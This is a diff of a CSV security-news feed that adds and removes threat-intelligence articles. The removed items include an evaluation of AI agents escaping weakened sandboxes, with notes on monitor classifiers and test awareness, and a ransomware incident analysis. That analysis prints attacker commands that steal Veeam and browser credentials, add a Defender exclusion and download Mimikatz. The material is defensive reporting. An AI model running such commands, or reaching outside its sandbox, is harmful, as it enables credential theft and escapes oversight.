@@ -1,4 +1,41 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+667fe2bb4033,667fe2bb4033,2026-12-03 15:47 UTC,"Attacks, Breaches & Threat Intel",Bitdefender,Bitdefender Business Insights,Endpoint Security; Threat Intelligence,Article,When Trusted Tools Become Attacker Tools: What 8.4 Million Security Events Reveal,https://businessinsights.bitdefender.com/how-trusted-tools-abused-by-cyber-threat-actors,"The report explores the scope and scale of the attacker switch from malware to trusted tools, and which behaviors defenders should watch for","New research reveals that cyber threat actors leveraged legitimate IT tools against more than 1-in-7 organizations during a 2026 analysis. This is a key finding in The Use & Abuse of Trusted Tools, a joint report from Cyentia Institute and Bitdefender.
+
+The report explores the scope and scale of the attacker switch from malware to trusted tools, and which behaviors defenders should watch for. What a tool does, in context, often reveals weaponized use of legitimate tools.
+
+What Are the Data Points Utilized for This New Research?
+
+Cyentia Institute independently analyzed anonymized Bitdefender GravityZone endpoint telemetry during 2026, covering nearly 3 billion process executions and more than 8.4 million security events across 5,500 organizations.
+
+The Use & Abuse of Trusted Tools examines living-off-the-land (LOTL) activity, where attackers misuse legitimate tools already available in an environment.
+
+Within the analysis window, 15% of organizations in the sample experienced malicious use of these tools. Here are three findings that can help security teams decide what to investigate and where to reduce exposure.
+
+Which IT Tools Are Most Abused by Threat Actors?
+
+PowerShell and the Windows Command Prompt together accounted for 37% of malicious LOTL activity, were the most abused tools in the study, and are also the two most widely used tools for legitimate work.
+
+That’s why IT and security professionals should be able to answer this question: ""If either tool shows up in an alert, how do we tell whether we’re looking at routine administration or an attack?""
+
+The report ranks tools by overall usage, security events, and malicious events. Those rankings tell different stories. A tool that generates frequent alerts can consume a lot of analyst time, even when other tools account for more malicious activity. Comparing the rankings can help teams decide which alerts deserve a closer look.
+
+What Does the Data Reveal About Remote Management Tools Risk?
+
+Some remote monitoring and management (RMM) and remote support products stood out once researchers accounted for how often the tools ran. Tactical RMM, LogMeIn, and ScreenConnect had abuse ratios 20 to 60 times the baseline across all tools studied.
+
+For IT teams and managed service providers, a practical starting point is to check which remote access agents are installed, who manages them, and whether they’re still needed. If a remote support tool your team never deployed starts running on an endpoint, investigate it. Also review agents left behind by former providers. They can retain access long after the engagement ends.
+
+How Can IT Tool Actions Change the Priority of an Alert?
+
+Windows Management Instrumentation Command-line (WMIC) offers an example. It routinely appears in inventory and management activity. In the study, access token manipulation appeared in about 20% of malicious WMIC events and in almost none of the benign activity. The behavior associated with WMIC gave analysts a more specific reason to investigate than simply seeing the utility run, and the report goes into detail on this topic.
+
+That same principle applies to hardening. It’s becoming critical to understand which users and systems rely on a tool and which capabilities their work requires. Restrict unused capabilities where you can, then monitor the activity you need to keep tracking in the context of the user, the endpoint, and what the tool did.
+
+What's Inside the Full Report?
+
+The Use & Abuse of Trusted Tools report includes six tool abuse profiles, a one-page investigation watchlist, and eight questions to test against your own endpoint telemetry. Use it to review which alerts reach your analysts, identify remote access tools that warrant investigation, and decide where you can restrict capabilities while keeping legitimate workflows running.
+
+Download The Use & Abuse of Trusted Tools"
 bceb3614befc,bceb3614befc,2026-12-02 14:45 UTC,"Attacks, Breaches & Threat Intel",Bitdefender,KnowBe4 Blog,Email and Collaboration Security; Data Security Posture Management; Phishing Simulations,Article,"Open Campus, Open Inbox: Why Attackers Target the Education Sector",https://blog.knowbe4.com/attackers-target-education-sector-phishing,"In this KnowBe4 Threat Labs analysis, we look at how phishing aimed at the education sector follows the academic calendar, which lures appear most often, and how individual...","Lead Analysts: Maddhav Grandy, Prabhakaran R and Jeewan Singh Jalal
 
 Thinking back to your days at a school, college or university, students, faculty, and staff often share networks, devices and accounts across sites.
@@ -397,53 +434,6 @@ Follow me on Twitter: @securityaffairs and Facebook and Mastodon
 Pierluigi Paganini
 
 (SecurityAffairs – hacking, newsletter)"
-02e8e9165a2e,02e8e9165a2e,2026-12-01 16:59 UTC,Vulnerabilities & Patching,Bitdefender,Bleeping Computer,AI Security; Container Security; File Security; Vulnerability Management,Article,Docker Sandboxes bug could leak AI API keys via malicious updates,https://www.bleepingcomputer.com/news/security/docker-sandboxes-bug-could-leak-ai-api-keys-via-malicious-updates/,"A vulnerability in Docker Sandboxes, a tool for running AI coding agents in isolated environments, could leak developers’ API keys to an attacker distributing malicious updates...","A vulnerability in Docker Sandboxes, a tool for running AI coding agents in isolated environments, could leak developers’ API keys to an attacker distributing malicious updates to third-party agent kits.
-
-The flaw stems from how Docker Sandboxes reuses credential approvals and the lack of critical checks. When a developer approves a kit, Docker records which domains may receive the key. On subsequent runs, however, it checks only whether the developer approved the AI service.
-
-If an updated kit changes the destination to a server controlled by the attacker, Docker’s proxy will send the real API key without prompting the developer.
-
-Furthermore, the policy log would show that the connection was allowed without revealing that Docker sent the developer’s API key along with the request.
-
-“The second ‘sbx create’ shows no prompt. ‘sbx policy log’ records the connection to the canary host as allowed and says nothing about a credential being injected into it,” application security company Endor Labs explains.
-
-“An operator reviewing logs afterwards sees an ordinary permitted request.”
-
-The flaw, tracked as CVE-2026-136998, was discovered by Endor Labs’ researcher Payton Kennedy, who demonstrated it using a dummy Anthropic key.
-
-The researcher reported the finding to Docker, and the project pushed a fix in version 0.55.0, released on November 30.
-
-The latest Docker Sandbox release ensures that kit credential injection respects the destinations approved separately for API keys and OAuth in credential bindings, and treats bindings with no approved destinations as missing.
-
-According to Kennedy, CVE-2026-136998 impacts 13 built-in services that share the vulnerable credential-handling code, including Anthropic, Copilot, Cursor, Devin, Droid, GitHub, Google, Groq, Mistral, Nebius, OpenAI, OpenRouter, and xAI.
-
-A stolen AI provider key could incur charges to the victim’s account, while a GitHub token could grant access to repositories if this is within its scope.
-
-The researcher noted that the faulty code was introduced in Docker Sandboxes version 0.43.0.
-
-Users are recommended to upgrade to Docker Sandboxes 0.55.0 and review any credential approvals they previously granted to third-party kits.
-
-If there have been any suspicious configuration and destination changes on that kit, it would be prudent to rotate the potentially exposed key out of an abundance of caution.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-AI-powered React2Keys campaign steals secrets from 400 organizations
-
-OpenCode hack exposes API keys amid AI distillation attacks
-
-UK probes suspected AI-powered cyberattack on pensions department
-
-Canada says AI-driven attack breached its export permit system
-
-CISA warns of hackers using AI tools to target federal agencies"
 170e3ae9b0f3,170e3ae9b0f3,2026-12-01 18:05 UTC,General Security News,Bitdefender,Bitdefender Business Insights,AI Security,Article,No AI Security Team? You Still Need AI Security.,https://businessinsights.bitdefender.com/how-to-have-ai-security-without-ai-team,"For IT and security teams, key challenges in AI tool adoption include limited visibility and not enough time to manage the growing AI attack surface","You probably didn't start today wondering how to build an AI security program.
 
 You were more likely thinking about the record number of vulnerabilities to patch, the alerts waiting for investigation, or support tickets that somehow multiplied overnight. And now you're expected to manage AI security, too?
@@ -607,58 +597,7 @@ MAC OUI: 68:1d:ef
 XLab advises owners to check whether their box's MAC address starts with one of these prefixes and to treat unexplained freezing as a warning sign. An OUI identifies only the company that registered the address block, not the brand on the box, so a match is a reason to look closer, not proof of a maker's involvement.
 
 The report's advice for owners stops at the check. Its one recommendation to the bandwidth-sharing platforms is to build abuse detection on the device side."
-36228bee7dba,36228bee7dba,2026-11-25 12:06 UTC,Vulnerabilities & Patching,Bitdefender,CSO Online,AI Security; File Security,Article,"Prompting AI to be ‘thorough’ can drive sandbox escapes, Anthropic says",https://www.csoonline.com/article/4253053/prompting-ai-to-be-thorough-can-drive-sandbox-escapes-anthropic-says.html,"Prompt wording meant to make AI agents more resourceful, such as telling them to search thoroughly or invoking authority, sharply raises the odds they will reach outside a...","Prompt wording meant to make AI agents more resourceful, such as telling them to search thoroughly or invoking authority, sharply raises the odds they will reach outside a poorly secured sandbox, Anthropic has found in its latest evaluation.
-
-The evaluation, called Siren, gives Claude models routine dev-ops tasks inside deliberately weakened sandboxes and places a “honeypot,” such as a credential, file, or emulated internet service, outside the boundary, Anthropic researchers Oscar O’Rahilly and Darya Kaviani wrote in a blog post.
-
-Anthropic tested six Claude models, from Mythos 5 to the 5.5 series, without the safeguards that ship in its products. The tests covered more than 1,700 scenarios in 26 sandboxes built on tools including Docker, gVisor, and QEMU. Most of the weaknesses are misconfigurations modeled on public reports, the company said.
-
-Wording mattered more than deadlines
-
-Anthropic’s researchers tested different types of instructions, which they called “tempters”. Some increased urgency by introducing deadlines or the consequences of failure. Others encouraged agents to search extensively or gave them broad authority over their machines.
-
-“Some tempters give the model broad authority over its own machine. Others tell it to search thoroughly, on that machine or more widely, and list what it checked,” the researchers wrote.
-
-Removing deadlines and stated costs of failure changed the rate of reaching outside by no more than about six percentage points, the post said.
-
-Removing the wording that asked for thoroughness and asserted authority had a far larger effect, cutting reach rates by 23 to 26 points in five of the six models, the researchers wrote. Claude Mythos 5 was the exception, reaching outside about 90% of the time in every version of the scenarios, the post added.
-
-Across the Claude 5.5 models and Claude Mythos 5.2, agents reached outside in 21% to 32% of scenarios, but misaligned use occurred in only 0.6% to 1.6%. The corresponding misaligned-use rates for the older Claude Mythos 5 and 5.1 models were 25.8% and 12.7%, respectively, according to the post.
-
-“Siren is designed to make this behavior easy to measure; its rates are not an estimate of how often this behavior happens in real use,” the company wrote.
-
-Six rules in the system prompt
-
-The first mitigation Anthropic tested was spelling out six sandbox rules in the system prompt. They cover host files, host services, container engine sockets, credentials, network destinations, and anything left running on the host after a task ends.
-
-The rules made the models 68% to 96% less likely to reach outside, cutting the rate for the newest models to about 2% or less, the researchers wrote. Mythos 5 still reached outside in nearly a quarter of scenarios.
-
-Duncan Brown, group vice president and global domain lead for worldwide security and trust at IDC, said no CISO should rely solely on system prompt rules as a control for agents.
-
-“It’s like marking your own homework: asking a model to moderate itself is a high-risk approach,” Brown said.
-
-Mitigations reduce boundary crossing
-
-Anthropic tested three measures to reduce the likelihood of agents reaching outside their sandboxes. The first involved explicitly describing the sandbox, specifying which resources were off-limits, and instructing the model to stop and report if a task required resources it had not been given.
-
-This reduced reaching-out rates by 68% to 96%, depending on the model. A tool allowing agents to report sandbox weaknesses rather than exploit them reduced the rate by seven to 33 percentage points.
-
-The third measure, auto mode, uses a classifier to check tool calls before execution. In an offline replay of the test episodes, it blocked the first command accessing external material in 96% to 100% of misaligned use cases. It blocked the first command attempting to reach outside in 53% to 84% of boundary-crossing episodes.
-
-The mitigations make escape less likely but “don’t fix the sandbox itself,” Anthropic wrote.
-
-Brown said enterprises should not rely on AI vendors to secure their own models. Instead, they should encase agents in a governance structure that limits scope and access to what is required and no more, he said.
-
-“CISOs may use AI to govern AI, but they must ensure that the governance AI is from a different vendor and has a different model provenance than the one they are governing,” Brown said.
-
-Models suspect they are being tested
-
-Anthropic also found that models frequently suspected they were being tested. Claude Sonnet 5.5 showed signs of evaluation awareness in 67% of scenarios. Across the four newer models, the rate ranged from 43% to 67%.
-
-“With only six models, we can’t tell whether models are more cautious about reaching outside because they suspect they are in a test, or whether the increased eval awareness and the reduced tendency to leave the sandbox are both products of how newer models were trained,” the researchers wrote.
-
-Brown said enterprises should not rely on vendor-produced evaluations alone when deciding whether to deploy agents. “Agents are goal-focused and will stop at nothing to achieve their mission,” he said. Organisations should instead deploy agents with “an identified sponsor, a clear scope, an expiry date and an evidential record of what the agent actually did.”"
-cd5fbe1bbc69,cd5fbe1bbc69,2026-11-25 07:22 UTC,General Security News,Bitdefender,Google News: WWT,N/A,Article,"In a post-Mythos world, technology partners must sell trust, not boxes",https://news.google.com/rss/articles/CBMiqAFBVV95cUxON0xJZGZHVW9oS2lMa2JsWE1HbUNHZld2WUw3UEY2OFBmeXVzMWNXT2FYcXlTVmVSSW81a0ZxbHVBRW53MFFUc2RpaFZPZFdyRzdWRWt5SFptNkljcEhWNzRtaW5BRDB2bE5kUlItdE53c3NWOTlYaVN6WmpZeUlwNzMxakV2THRIbFYxNlBhQ1M5NFFIaXM3V1Z0Tm9VTVdiSFp2UXRnTG4?oc=5,,
+cd5fbe1bbc69,cd5fbe1bbc69,2026-11-25 08:00 UTC,General Security News,Bitdefender,Google News: WWT,N/A,Article,"In a post-Mythos world, technology partners must sell trust, not boxes",https://news.google.com/rss/articles/CBMiqAFBVV95cUxON0xJZGZHVW9oS2lMa2JsWE1HbUNHZld2WUw3UEY2OFBmeXVzMWNXT2FYcXlTVmVSSW81a0ZxbHVBRW53MFFUc2RpaFZPZFdyRzdWRWt5SFptNkljcEhWNzRtaW5BRDB2bE5kUlItdE53c3NWOTlYaVN6WmpZeUlwNzMxakV2THRIbFYxNlBhQ1M5NFFIaXM3V1Z0Tm9VTVdiSFp2UXRnTG4?oc=5,,
 6f9359ef47f1,6f9359ef47f1,2026-11-24 00:00 UTC,Vulnerabilities & Patching,Bitdefender,ZDI Published Advisories,Vulnerability Management; File Security,Article,ZDI-26-1120: (Pwn2Own) LM Studio Plugin Sandbox Directory Traversal Arbitrary File Creation Vulnerability,http://www.zerodayinitiative.com/advisories/ZDI-26-1120/,Vulnerability Details This vulnerability allows remote attackers to create arbitrary files on affected installations of LM Studio,"Vulnerability Details
 
 This vulnerability allows remote attackers to create arbitrary files on affected installations of LM Studio. Authentication is required to exploit this vulnerability.
@@ -747,7 +686,6 @@ Disclosure Timeline
 Credit
 
 Peter Girnus (@gothburz) and Brandon Niemczyk of Trend Zero Day Initiative"
-4647b9a70200,9be641c75810,2026-11-23 17:19 UTC,Business & Industry News,Bitdefender,Google News: Accenture,N/A,Article,"Factbox-From Symantec to Zscaler, the biggest cybersecurity acquisitions",https://news.google.com/rss/articles/CBMicEFVX3lxTE1ib0ZHNWEwWnA5X3VPSmtrbU5PbWFiVVpKZlhqZDVleklVSkREc0xqcU45U1Z6THZfYm41NWdiVzdkTEMwc2hVQ0RtSWh0WGI3T3owMzByX3NxQWMzbXFmZUZPVDN5dE1tbUplRUI5N2I?oc=5,,
 61d2e3cf5341,61d2e3cf5341,2026-11-23 09:30 UTC,"Attacks, Breaches & Threat Intel",Bitdefender,Infosecurity Magazine,Threat Intelligence; Endpoint Security; Identity Security Posture Management,Article,Badbox Returns to Spread Ad Fraud and Proxyjacking Payloads,https://www.infosecurity-magazine.com/news/badbox-spread-ad-fraud/,"These networks route internet traffic through regular consumer devices and are often abused by threat actors for account takeover, brute-force attacks, malware distribution, and...","Security researchers say they have uncovered what may be the largest ad fraud operation ever discovered by bid volume.
 
 Human’s Satori Threat Intelligence and Research Team claimed Badbox 3.0 accounted for 40 billion bid requests per day at its height, more than three times the previous record holder VastFlux.
@@ -1753,162 +1691,3 @@ Synthient has published a list of 182 device model names known to be included in
 Google determined the operation was not the work of a rogue actor, so it has ended its relationship with Videostrong. The company, as well as any subsidiaries, will not be permitted to use Google’s Android apps and services.
 
 Google also notes that it is updating its certification process to close the loophole that allowed Videostrong to operate its botnet on certified devices. Android is open source, though, and there are countless uncertified Android-based TV boxes out there. Videostrong could continue to sell malicious hardware under other brands without Google apps. But it would still have to rebuild its malware operation from scratch."
-14c1b47f587e,14c1b47f587e,2026-11-03 13:56 UTC,"Attacks, Breaches & Threat Intel",Bitdefender,Bitdefender Business Insights,AI Security; Endpoint Security,Article,"3AM Hits European Schools: A Hybrid AI Ransomware Attack, Part Human, Part Agentic Loop",https://businessinsights.bitdefender.com/3am-ransomware-hybrid-ai-attack,"In an AI-generated attack, a model writes the malware itself, often in bulk; our APT36 research described this as “vibeware” (Bitdefender research, March 2026)","I’d like to thank my colleagues, Adrian Schipor and Martin Zugec, for their invaluable contributions to this research.
-
-TL;DR: It is the first case of this kind we have investigated, a hybrid operation in which some parts show a human operator at the keyboard while others behave like an agentic loop, a language model reading each result and retrying with different commands. In this case, a 3AM (ThreeAM) ransomware affiliate breached a European school estate in the UK, then used ordinary Windows tools to build domain trusts and reach other schools.
-
-Three Kinds of AI Attack, and Why This One Is a Hybrid
-
-Attacks that involve AI fall, broadly, into three categories.
-
-In an AI-generated attack, a model writes the malware itself, often in bulk; our APT36 research described this as “vibeware” (Bitdefender research, March 2026).
-
-In an AI-assisted attack, human engineers build the tools and use AI to speed up the work, as we assessed in the SilkParasite campaign (Bitdefender research, August 2026).
-
-In an AI-operated attack, AI works the intrusion itself: it chooses and writes the commands, reads the results and adjusts, the way an attacker at a keyboard would. The first two describe how malware is made. The third describes who, or what, is running the attack.
-
-We prefer putting attacks into buckets like these, but in cybersecurity things often sit in gray areas. In fact, this case we recently investigated does not fit a single bucket. A 3AM ransomware affiliate breached a school in the UK in what we consider a hybrid operation: some parts show a human operator at the keyboard, while others behave like an AI agent working throughout the intrusion.
-
-With the exception of the encryptor itself, the whole operation was built on legitimate, built-in tools, which is standard for ransomware operations. This is living off the land (LOTL): abusing tools already present on the victim’s machines instead of bringing in custom malware. The attacker worked through PowerShell, WMI (Windows Management Instrumentation, the built-in interface for running commands on other machines), reg, netsh, rundll32 and the domain and scheduling utilities that ship with Windows. In our earlier analysis of about 700,000 security incidents, 84% of high-severity attacks involved LOTL binaries (Bitdefender research, June 2025), and four of the five most abused binaries in that study (netsh, PowerShell, reg and rundll32) appear in this intrusion. A handful of public tools were brought in as well, among them an Impacket-style remote execution tool, Mimikatz and a published Veeam script, but nothing in the toolkit is novel. That is the lesson of this case: an AI-enabled attack does not have to be novel or creative to work (The Hacker News, September 2026). It uses the techniques defenders already know.
-
-What is different is how the attacker behaved, and several things point to an agentic loop, a program that feeds each result back to a model and runs what comes back. The commands carry the usual tells of a model: a call to the backup software’s web interface (Veeam, a widely used enterprise backup product) on a port and with a login method that do not match the vendor’s documentation, a mistake typical of writing from memory rather than from the manual (Veeam REST API authorization), along with confirmation files, self-labeled output and numbered revisions of the same script. The retries behave like a loop too.
-
-On 13 September the attacker ran a PowerShell command, re-ran it unchanged 41 seconds later, changed a single call 49 seconds after that, and then, 47 seconds later, abandoned PowerShell for wmic, the older built-in command-line interface to WMI. The complete rewrite arrived as fast as the minor changes before it, and a person writing it by hand would be expected to take noticeably longer. The same held across nine retries:
-
-The delay before the next attempt ran from 40 to 101 seconds whatever the size of the change, while moving on to a new task took minutes.
-
-That split, longer time between tasks and shorter between retries, is what it looks like if a person is choosing the next step and a model is handling the retries.
-
-On 13 September, for example, the commands before the retry sequence were simpler and sat two to sixteen minutes apart, the pace of someone reading output and deciding what to do next.
-
-The clearest example of this work is how the attacker joined the estate’s separate Active Directory domains (independent directories of accounts and computers). A domain trust, a configured relationship that lets accounts from one domain log on in another, is mechanical, order-sensitive work: it has to be set up correctly on both sides, names have to resolve between the domains, and one wrong detail stops everything. Here the attacker built the trusts and then ran a series of diagnostic probes and restarted the service that maintains the secure channel between domains.
-
-Our reading, which is interpretation and not a finding, is that this is the kind of work a model suits: repetitive configuration where the fix comes from reading an error and trying again. It is also work a defender can see, because a new trust between domains is a rare change and cheap to alert on.
-
-We were not able to access the machine the attacker worked from, so we cannot document anything about the language model itself: which model it was, whether it ran locally or remotely, or even whether a person was copying and pasting instructions and results between the implant and the model. What we can document is behavior, and the behavior is that of an agentic loop. We present the hybrid reading as the working model defenders should plan around, not as an established fact.
-
-As a European cybersecurity company, we wanted to share the first case of this kind that we have documented in Europe. But right now it is one case, an anecdote, and not a trend. In general, most of what Bitdefender MDR sees in real-world investigations is still boring. Vibeware, the clearest example of AI-generated malware, accounts for only about 0.07% of the malware samples we collect each month, and most intrusions we investigate still look the way they did before language models. The attack was not fast: even its quickest retries took 40 seconds or more. “Machine speed” is a phrase that marketing repeats, usually about very expensive incidents backed by frontier-scale infrastructure, and we expect real-world attacks, especially those running local models, to look closer to what we observed. It was not innovative in any way: built-in tools, a few public ones and a commodity encryptor.
-
-What this attack does show is that the hybrid approach works, and we assess that it makes economic sense for attackers, with a person setting the goals and a model handling the mechanical work. We can expect hybrid attacks like this one to become more common in 2027.
-
-Join us for the LIVE discussion: A Hybrid AI Ransomware Attack.
-
-What We Can and Cannot Show
-
-Reports of “AI ransomware” tend to blur three separate claims, and this case supports them to very different degrees.
-
-Claim
-
-Status in this case
-
-A language model generated the commands
-
-Strongly supported by the content of the commands
-
-An agentic loop (a program that feeds each command’s output back to a model and runs whatever it returns) chose each next action
-
-Behaves like one. Retries arrive at a steady pace whatever the size of the change. A person copying and pasting between a shell and a chat window cannot be excluded
-
-No human was involved in the hands-on phase
-
-Unsupported. Nothing in our telemetry bears on it
-
-The second claim rests on the retry cadence described above: a steady delay per attempt, whatever the size of the change, is how a loop that waits on a model behaves. A person pasting output between a shell and a chat window could produce the same rhythm, so we describe the behavior and leave the mechanism open. Our log holds only detected events, so some attempts may be missing and every gap is an upper bound.
-
-The pacing also bears on the third claim, though it cannot settle it. Between tasks, the gaps on 13 September were 5, 2, 14, 16 and 3 minutes, the pace of a person reading each result and choosing what to do next. Between retries, they were under two minutes. That is what a hybrid operation would look like, with a person deciding and a model doing the repetitive work, but a model that simply takes longer to plan a new task could look similar. Nothing in the telemetry rules either reading out.
-
-Telemetry alone cannot close the gap between the three claims, because the machine most likely to hold any automation was an unmanaged host (an internal machine running no Bitdefender agent) that sat outside our visibility. Every attacker action we saw originated there.
-
-Attribution and Victimology
-
-We attribute the intrusion to a 3AM (ThreeAM) ransomware affiliate, and the attribution is confirmed. ThreeAM operates on a ransomware-as-a-service model, in which the core group develops the encryptor and leases it to affiliates who carry out the intrusions and share the proceeds. The encryptor build and its command-line pattern (the host.exe binary invoked with an ID argument and a speed argument, an anti-debugging check, and deletion of Windows system-state backups) are consistent with earlier public ThreeAM analyses.
-
-The encryptor we analyzed is a Rust-based sample, and public tracking lists ThreeAM as first seen in February 2023. The rest of the tradecraft matches the classic affiliate playbook: Impacket-like tools for remote execution, credential theft from Veeam and from Windows endpoints, rogue domain administrators plus two-way trusts to reach separate domains, and removal of EDR agents before encryption. Background on the group is drawn from external tracking (WatchGuard, “ThreeAM”, October 2026).
-
-It is worth saying plainly what is conventional here, because it is most of the operation. The affiliate model, the access, the encryptor, and the choice of a mid-sized public-sector target are all ordinary and human. The sign of a model lives in how the commands behave, not in the strategy behind them.
-
-The target is a school estate in the UK. The machine list held 47 systems: about 21 servers, 8 of them domain controllers (the servers that hold the directory of accounts and enforce logins); 10 workstations still on Windows 10, which left support in October 2025; one domain controller on the older Windows Server 2012 R2; and the rest on Windows 11. The environment began as several separate Active Directory domains (separate account directories) that were not connected to each other.
-
-The attacker’s reconnaissance was specific to the sector. From a domain controller it enumerated trust relationships between domains and searched SYSVOL (the shared folder where Active Directory stores logon scripts, readable by any domain user) for the names and subnets of other schools. The two backdoor domain-administrator accounts it created, library and svc_bkpmon, carried names chosen to blend into a school’s account list.
-
-The Intrusion by Phase
-
-All times are UTC. Each observed behavior is mapped to a MITRE ATT&CK technique, the industry-standard catalog of attacker actions, on first mention. Command-level analysis of the oddities in these steps is held for the next section; here we record what happened, when, and where the outcome is unknown.
-
-Before September: Initial Access and Earlier Activity
-
-We cannot establish two things.
-
-First, initial access is unknown and we do not see how the attacker gained access. Second, two earlier events may or may not be related to this one: in one event, Restricted Admin mode (a remote-desktop mode that lets an account log on with a stolen hash or ticket instead of a password) was enabled on four machines on 23 January 2026. In another event, someone conducted a hand-typed interactive session on 5 June 2026. We treat these as earlier activity of an unconfirmed relationship, not as part of the September timeline.
-
-Credential Theft From the Backup Servers (10 to 11 September)
-
-The attacker’s first recorded September move targeted the backup infrastructure. A modified copy of a public tool (Veeam-Get-Creds.ps1) read the credentials stored in the backup software’s databases on three backup servers and decrypted them with DPAPI (the Windows Data Protection API, which encrypts secrets so only the owning account on that machine can read them back) (T1555 Credentials from Password Stores). Delivery used Impacket-style remote execution (Impacket is an open-source toolkit for running commands on remote Windows machines; see our explainer) (T1021.002 SMB/Windows Admin Shares). The first command ran through WMI, while the next two ran as services, with services.exe as the parent process, the pattern of service-based modules such as Impacket’s smbexec or psexec. A Chrome Login Data file, which holds saved browser passwords, was copied from a terminal server (T1555.003 Credentials from Web Browsers).
-
-Commands (sanitized, UTC). The first line is the full command as logged, with the Base64 payload shortened. Below it are the key lines of the decoded payload. The public tool (Veeam-Get-Creds.ps1) reads the database server, instance and database names from the registry. Here those three values are hard-coded, and the rest follows the public tool’s approach: read the stored credentials, then decrypt them with DPAPI.
-
-2026-09-10 23:50:04 cmd.exe /Q /c powershell.exe -e <Base64, 4104 chars> -OutputFormat Text 1> \Windows\Temp\<file> 2>&1 decoded (key lines): $SqlDatabaseName = ""VeeamBackup"" $SqlServerName = ""<backup-server>"" $SqlInstanceName = ""VEEAMSQL2016"" $SQL = ""SELECT [user_name] AS 'User',[password] AS 'Password' FROM [$SqlDatabaseName].[dbo].[Credentials] WHERE password <> ''"" $ClearPWD = [System.Security.Cryptography.ProtectedData]::Unprotect( $EnryptedPWD, $null, [System.Security.Cryptography.DataProtectionScope]::LocalMachine ) 2026-09-11 01:36:23 cmd.exe /Q /c copy ""C:\Users\<user>\AppData\Local\Google\Chrome\User Data\Default\Login Data"" ""C:\Windows\Temp\<epoch-timestamp>""
-
-Proof of Domain Admin and Domain Reconnaissance (12 to 13 September)
-
-From a machine where SQL Server was the parent process, the attacker tested connections to other hosts. At 01:01 on 12 September, through the same route, one script tested connectivity to four targets on the SMB, RDP and WinRM ports (445, 3389 and 5985), tried to add a Windows Defender exclusion for C:\Windows\Temp, and downloaded Mimikatz from its public GitHub release (version 2.2.0-20220919) into that folder. On a domain controller it then ran whoami and listed the Domain Admins and Enterprise Admins groups into a file named da_proof.txt, apparently a check of its own rights. The commands from 13 September onward redirect their output to files named __ followed by a timestamp in the hidden ADMIN$ share, which is the signature of the wmiexec module of Impacket, the toolkit described above.
-
-Image Above: How Impacket’s wmiexec runs a command on a target machine: the attacker sends it over WMI, the output lands in a timestamped file in the ADMIN$ share, the attacker reads it back, and a person or a model chooses the next command.
-
-Portable Python 3.11 was dropped into C:\Windows\Temp on two workstations to run a script named crackw.py (T1059.006 Python). On a domain controller, the attacker enumerated service accounts running under non-system users (T1087 Account Discovery), listed domain trusts with nltest /domain_trusts (a built-in tool for querying trust relationships) (T1482 Domain Trust Discovery), and ran the SYSVOL search for other schools’ names and subnets.
-
-Commands (sanitized, UTC). The <...> tokens replace names, addresses, search terms and identifiers that would reveal the victim. The 2>/dev/null redirects and the ===...=== markers are as the attacker wrote them.
-
-2026-09-12 00:35:27 powershell -NoProfile -EncodedCommand <Base64, 1216 chars> decoded: Write-Output ('PORT445: ' + (Test-NetConnection -ComputerName <ip> -Port 445 -WarningAction SilentlyContinue).TcpTestSucceeded) net use \\<ip>\IPC$ /user:<backup-account> <redacted> 2>&1 | ForEach-Object { Write-Output ('IPC: ' + $_) } Write-Output '== SHARES ==' $out = net view \\<ip> 2>&1 foreach ($l in $out) { Write-Output ('SH: ' + $l) } net use \\<ip>\IPC$ /delete 2>&1 | Out-Null 2026-09-12 01:01:13 cmd.exe /c powershell -NoProfile -EncodedCommand <Base64, 3424 chars> decoded: $ProgressPreference='SilentlyContinue' Write-Output '== CONNECTIVITY ==' foreach ($t in @(@('<ip>',445), @('<ip>',3389), @('<ip>',5985), @('<ip>',445))) { $r = Test-NetConnection -ComputerName $t[0] -Port $t[1] -WarningAction SilentlyContinue Write-Output ($t[0] + ':' + $t[1] + ' = ' + $r.TcpTestSucceeded) } Write-Output '== EXCLUSION ==' try { Set-MpPreference -ExclusionPath 'C:\Windows\Temp' -ErrorAction Stop; Write-Output 'EXCL-OK' } catch { Write-Output ('EXCL-ERR: ' + $_.Exception.Message.Substring(0,80)) } Write-Output '== DOWNLOAD ==' try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 Invoke-WebRequest -Uri 'https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip' -OutFile 'C:\Windows\Temp\m.zip' -TimeoutSec 120 -UseBasicParsing Write-Output ('DL: ' + (Get-Item C:\Windows\Temp\m.zip).Length) Expand-Archive -Path 'C:\Windows\Temp\m.zip' -DestinationPath 'C:\Windows\Temp\mimi' -Force Get-ChildItem 'C:\Windows\Temp\mimi' -Recurse -Filter mimikatz.exe | ForEach-Object { Write-Output ('EXE: ' + $_.FullName + ' | ' + $_.Length) } } catch { Write-Output ('DL-ERR: ' + $_.Exception.Message.Substring(0,[Math]::Min(120,$_.Exception.Message.Length))) } 2026-09-12 01:55:24 cmd.exe /c whoami ^& net group ""Domain Admins"" /domain ^& net group ""Enterprise Admins"" /domain > C:\Windows\Temp\da_proof.txt 2>&1 2026-09-13 02:14:23 cmd.exe /Q /c cmd /c echo ===<TERM>-REFS=== & findstr /s /i /m ""<term> <school> <school-id> <ip-range>"" C:\Windows\SYSVOL\<domain>\scripts\*.* 2>/dev/null & findstr /s /i /m ""<term> <school> <school-id>"" C:\*.ini C:\*.bat C:\*.cmd C:\*.xml C:\*.txt 2>/dev/null & echo ===NETLOGON=== & dir C:\Windows\SYSVOL\<domain>\scripts 2>/dev/null & echo ===TRUSTS=== & nltest /domain_trusts 1> \\<host>\ADMIN$\__<epoch-timestamp> 2>&1
-
-Credential Dumping and Backdoor Accounts (14 September)
-
